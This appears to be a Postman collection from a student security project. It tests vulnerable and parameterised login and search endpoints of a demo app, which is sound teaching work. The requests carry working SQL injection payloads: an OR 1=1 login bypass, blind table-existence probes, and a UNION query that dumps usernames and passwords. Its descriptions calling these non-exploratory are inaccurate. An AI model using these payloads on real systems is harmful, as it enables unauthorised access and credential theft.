@@ -1,0 +1,545 @@
+{
+	"info": {
+		"_postman_id": "91135de8-f099-4734-bb7d-d074dd9bf4a6",
+		"name": "SQL Injection - Trabalho de Seguranca",
+		"description": "Coleção para demonstrar endpoints vulneráveis vs seguros com payloads seguros (controle válido, inválido e teste com apóstrofo). Não contém payloads exploratórios.",
+		"schema": "https://schema.getpostman.com/json/collection/v2.1.0/collection.json",
+		"_exporter_id": "22120902",
+		"_collection_link": "https://grey-crescent-476736.postman.co/workspace/MyWorkspace~08839936-922d-4522-9622-f56b8b6182e4/collection/22120902-91135de8-f099-4734-bb7d-d074dd9bf4a6?action=share&source=collection_link&creator=22120902"
+	},
+	"item": [
+		{
+			"name": "vuln/login- Autenticação Bypass - Senha válida",
+			"event": [
+				{
+					"listen": "test",
+					"script": {
+						"exec": [
+							"pm.test(\"Status is 200 or 401\", function () {",
+							"  pm.expect([200,401]).to.include(pm.response.code);",
+							"});",
+							"pm.test(\"Response is JSON\", function () {",
+							"  pm.response.to.have.jsonBody();",
+							"});"
+						],
+						"type": "text/javascript",
+						"packages": {}
+					}
+				}
+			],
+			"request": {
+				"method": "POST",
+				"header": [
+					{
+						"key": "Content-Type",
+						"value": "application/json"
+					}
+				],
+				"body": {
+					"mode": "raw",
+					"raw": "{\r\n    \"username\": \"bob\", \r\n    \"password\": \"password2\"\r\n}",
+					"options": {
+						"raw": {
+							"language": "json"
+						}
+					}
+				},
+				"url": {
+					"raw": "{{baseUrl}}/vuln/login",
+					"host": [
+						"{{baseUrl}}"
+					],
+					"path": [
+						"vuln",
+						"login"
+					]
+				},
+				"description": "Login no endpoint vulnerável (controle válido)."
+			},
+			"response": []
+		},
+		{
+			"name": "vuln/login - Autenticação Bypass - Senha inválida",
+			"event": [
+				{
+					"listen": "test",
+					"script": {
+						"exec": [
+							"pm.test('Status is 401 or 200', ()=> pm.expect([401,200]).to.include(pm.response.code));"
+						],
+						"type": "text/javascript",
+						"packages": {}
+					}
+				}
+			],
+			"request": {
+				"method": "POST",
+				"header": [
+					{
+						"key": "Content-Type",
+						"value": "application/json"
+					}
+				],
+				"body": {
+					"mode": "raw",
+					"raw": "{\r\n    \"username\": \"bob\",\r\n    \"password\": \"senha incorreta\"\r\n}",
+					"options": {
+						"raw": {
+							"language": "json"
+						}
+					}
+				},
+				"url": {
+					"raw": "{{baseUrl}}/vuln/login",
+					"host": [
+						"{{baseUrl}}"
+					],
+					"path": [
+						"vuln",
+						"login"
+					]
+				},
+				"description": "Login inválido (senha errada) no endpoint vulnerável."
+			},
+			"response": []
+		},
+		{
+			"name": "vuln/login - Autenticação Bypass - Login efetuado",
+			"event": [
+				{
+					"listen": "test",
+					"script": {
+						"exec": [
+							"pm.test('Status observed', ()=> pm.expect([200,400,401,500]).to.include(pm.response.code));"
+						],
+						"type": "text/javascript",
+						"packages": {}
+					}
+				}
+			],
+			"request": {
+				"method": "POST",
+				"header": [
+					{
+						"key": "Content-Type",
+						"value": "application/json"
+					}
+				],
+				"body": {
+					"mode": "raw",
+					"raw": "{\r\n    \"username\": \"' OR 1=1 #\",\r\n    \"password\": \"' OR 1=1 #\"\r\n}",
+					"options": {
+						"raw": {
+							"language": "json"
+						}
+					}
+				},
+				"url": {
+					"raw": "{{baseUrl}}/vuln/login",
+					"host": [
+						"{{baseUrl}}"
+					],
+					"path": [
+						"vuln",
+						"login"
+					]
+				},
+				"description": "Teste com apóstrofo para evidenciar interpolação em logs (não é payload exploratório)."
+			},
+			"response": []
+		},
+		{
+			"name": "safe/login - Autenticação Bypass - Senha válida",
+			"event": [
+				{
+					"listen": "test",
+					"script": {
+						"exec": [
+							"pm.test('Status is 200', ()=> pm.response.to.have.status(200));"
+						],
+						"type": "text/javascript",
+						"packages": {}
+					}
+				}
+			],
+			"request": {
+				"method": "POST",
+				"header": [
+					{
+						"key": "Content-Type",
+						"value": "application/json"
+					}
+				],
+				"body": {
+					"mode": "raw",
+					"raw": "{\r\n    \"username\": \"bob\",\r\n    \"password\": \"password2\"\r\n}",
+					"options": {
+						"raw": {
+							"language": "json"
+						}
+					}
+				},
+				"url": {
+					"raw": "{{baseUrl}}/safe/login",
+					"host": [
+						"{{baseUrl}}"
+					],
+					"path": [
+						"safe",
+						"login"
+					]
+				},
+				"description": "Login no endpoint seguro (parâmetros)."
+			},
+			"response": []
+		},
+		{
+			"name": "safe/login - Autenticação Bypass - Senha inválida",
+			"event": [
+				{
+					"listen": "test",
+					"script": {
+						"exec": [
+							"pm.test('Status is 401 or 200', ()=> pm.expect([401,200]).to.include(pm.response.code));"
+						],
+						"type": "text/javascript",
+						"packages": {}
+					}
+				}
+			],
+			"request": {
+				"method": "POST",
+				"header": [
+					{
+						"key": "Content-Type",
+						"value": "application/json"
+					}
+				],
+				"body": {
+					"mode": "raw",
+					"raw": "{\r\n    \"username\": \"bob\",\r\n    \"password\": \"senha incorreta\"\r\n}",
+					"options": {
+						"raw": {
+							"language": "json"
+						}
+					}
+				},
+				"url": {
+					"raw": "{{baseUrl}}/safe/login",
+					"host": [
+						"{{baseUrl}}"
+					],
+					"path": [
+						"safe",
+						"login"
+					]
+				},
+				"description": "Login inválido no endpoint seguro."
+			},
+			"response": []
+		},
+		{
+			"name": "safe/login - Autenticação Bypass - Ataque sem sucesso",
+			"event": [
+				{
+					"listen": "test",
+					"script": {
+						"exec": [
+							"pm.test('Status observed', ()=> pm.expect([200,400,401,500]).to.include(pm.response.code));"
+						],
+						"type": "text/javascript",
+						"packages": {}
+					}
+				}
+			],
+			"request": {
+				"method": "POST",
+				"header": [
+					{
+						"key": "Content-Type",
+						"value": "application/json"
+					}
+				],
+				"body": {
+					"mode": "raw",
+					"raw": "{\r\n    \"username\": \"' OR 1=1 #\",\r\n    \"password\": \"' OR 1=1 #\"\r\n}",
+					"options": {
+						"raw": {
+							"language": "json"
+						}
+					}
+				},
+				"url": {
+					"raw": "{{baseUrl}}/safe/login",
+					"host": [
+						"{{baseUrl}}"
+					],
+					"path": [
+						"safe",
+						"login"
+					]
+				},
+				"description": "Teste com apóstrofo no endpoint seguro."
+			},
+			"response": []
+		},
+		{
+			"name": "vuln/search - Pesquisa normal",
+			"event": [
+				{
+					"listen": "test",
+					"script": {
+						"exec": [
+							"pm.test('Status is 200', ()=> pm.response.to.have.status(200));"
+						],
+						"type": "text/javascript",
+						"packages": {}
+					}
+				}
+			],
+			"request": {
+				"method": "GET",
+				"header": [],
+				"url": {
+					"raw": "{{baseUrl}}/vuln/search?q=M",
+					"host": [
+						"{{baseUrl}}"
+					],
+					"path": [
+						"vuln",
+						"search"
+					],
+					"query": [
+						{
+							"key": "q",
+							"value": "M"
+						}
+					]
+				},
+				"description": "Busca vulnerável por 'Mesa'."
+			},
+			"response": []
+		},
+		{
+			"name": "vuln/search - Blind SQL Injection - Erro",
+			"event": [
+				{
+					"listen": "test",
+					"script": {
+						"exec": [
+							"pm.test('Status observed', ()=> pm.expect([200,500]).to.include(pm.response.code));"
+						],
+						"type": "text/javascript",
+						"packages": {}
+					}
+				}
+			],
+			"request": {
+				"method": "GET",
+				"header": [],
+				"url": {
+					"raw": "{{baseUrl}}/vuln/search?q=' AND (SELECT COUNT(*) FROM tabela_nao_existente) > 0; %23",
+					"host": [
+						"{{baseUrl}}"
+					],
+					"path": [
+						"vuln",
+						"search"
+					],
+					"query": [
+						{
+							"key": "q",
+							"value": "' AND (SELECT COUNT(*) FROM tabela_nao_existente) > 0; %23"
+						}
+					]
+				},
+				"description": "Busca vulnerável com apóstrofo para evidenciar interpolação."
+			},
+			"response": []
+		},
+		{
+			"name": "vuln/search - Blind SQL Injection - Tabela descoberta",
+			"event": [
+				{
+					"listen": "test",
+					"script": {
+						"exec": [
+							"pm.test('Status observed', ()=> pm.expect([200,500]).to.include(pm.response.code));"
+						],
+						"type": "text/javascript",
+						"packages": {}
+					}
+				}
+			],
+			"request": {
+				"method": "GET",
+				"header": [],
+				"url": {
+					"raw": "{{baseUrl}}/vuln/search?q=' AND (SELECT COUNT(*) FROM users) > 0; %23",
+					"host": [
+						"{{baseUrl}}"
+					],
+					"path": [
+						"vuln",
+						"search"
+					],
+					"query": [
+						{
+							"key": "q",
+							"value": "' AND (SELECT COUNT(*) FROM users) > 0; %23"
+						}
+					]
+				},
+				"description": "Busca vulnerável com apóstrofo para evidenciar interpolação."
+			},
+			"response": []
+		},
+		{
+			"name": "vuln/search - UNION-Based SQL Injection - Vazamento",
+			"event": [
+				{
+					"listen": "test",
+					"script": {
+						"exec": [
+							"pm.test('Status observed', ()=> pm.expect([200,500]).to.include(pm.response.code));"
+						],
+						"type": "text/javascript",
+						"packages": {}
+					}
+				}
+			],
+			"request": {
+				"method": "GET",
+				"header": [],
+				"url": {
+					"raw": "{{baseUrl}}/vuln/search?q=' AND (SELECT COUNT(*) FROM users) > 0 UNION ALL SELECT id as id, username as name, password  as description FROM users; %23",
+					"host": [
+						"{{baseUrl}}"
+					],
+					"path": [
+						"vuln",
+						"search"
+					],
+					"query": [
+						{
+							"key": "q",
+							"value": "' AND (SELECT COUNT(*) FROM users) > 0 UNION ALL SELECT id as id, username as name, password  as description FROM users; %23"
+						}
+					]
+				},
+				"description": "Busca vulnerável com apóstrofo para evidenciar interpolação."
+			},
+			"response": []
+		},
+		{
+			"name": "safe/search - Pesquisa normal",
+			"event": [
+				{
+					"listen": "test",
+					"script": {
+						"type": "text/javascript",
+						"exec": [
+							"pm.test('Status is 200', ()=> pm.response.to.have.status(200));"
+						]
+					}
+				}
+			],
+			"request": {
+				"method": "GET",
+				"header": [],
+				"url": {
+					"raw": "{{baseUrl}}/safe/search?q=Mesa",
+					"host": [
+						"{{baseUrl}}"
+					],
+					"path": [
+						"safe",
+						"search"
+					],
+					"query": [
+						{
+							"key": "q",
+							"value": "Mesa"
+						}
+					]
+				},
+				"description": "Busca segura por 'Mesa'."
+			},
+			"response": []
+		},
+		{
+			"name": "safe/search - Blind SQL Injection - Não mostra se existe",
+			"event": [
+				{
+					"listen": "test",
+					"script": {
+						"exec": [
+							"pm.test('Status observed', ()=> pm.expect([200,500]).to.include(pm.response.code));"
+						],
+						"type": "text/javascript",
+						"packages": {}
+					}
+				}
+			],
+			"request": {
+				"method": "GET",
+				"header": [],
+				"url": {
+					"raw": "{{baseUrl}}/safe/search?q=' AND (SELECT COUNT(*) FROM tabela_nao_existe) > 0; %23",
+					"host": [
+						"{{baseUrl}}"
+					],
+					"path": [
+						"safe",
+						"search"
+					],
+					"query": [
+						{
+							"key": "q",
+							"value": "' AND (SELECT COUNT(*) FROM tabela_nao_existe) > 0; %23"
+						}
+					]
+				},
+				"description": "Busca vulnerável com apóstrofo para evidenciar interpolação."
+			},
+			"response": []
+		},
+		{
+			"name": "safe/search - UNION-Based SQL Injection - Não retorna os dados",
+			"event": [
+				{
+					"listen": "test",
+					"script": {
+						"exec": [
+							"pm.test('Status observed', ()=> pm.expect([200,500]).to.include(pm.response.code));"
+						],
+						"type": "text/javascript",
+						"packages": {}
+					}
+				}
+			],
+			"request": {
+				"method": "GET",
+				"header": [],
+				"url": {
+					"raw": "{{baseUrl}}/safe/search?q=' AND (SELECT COUNT(*) FROM users) > 0 UNION ALL SELECT id as id, username as name, password  as description FROM users; %23",
+					"host": [
+						"{{baseUrl}}"
+					],
+					"path": [
+						"safe",
+						"search"
+					],
+					"query": [
+						{
+							"key": "q",
+							"value": "' AND (SELECT COUNT(*) FROM users) > 0 UNION ALL SELECT id as id, username as name, password  as description FROM users; %23"
+						}
+					]
+				},
+				"description": "Busca vulnerável com apóstrofo para evidenciar interpolação."
+			},
+			"response": []
+		}
+	]
+}
